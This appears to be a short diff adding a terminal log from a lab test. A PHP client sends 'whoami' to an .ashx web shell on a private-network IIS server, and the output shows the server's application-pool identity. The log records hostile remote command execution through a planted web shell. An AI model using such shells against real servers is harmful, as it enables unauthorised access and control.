@@ -1,0 +1,4 @@
+$ php work/aspx-connect/d_send.php http://192.168.142.137:8086/d3b_ashx_encresp.ashx whoami
+CMD: whoami
+---
+iis apppool\defaultapppool
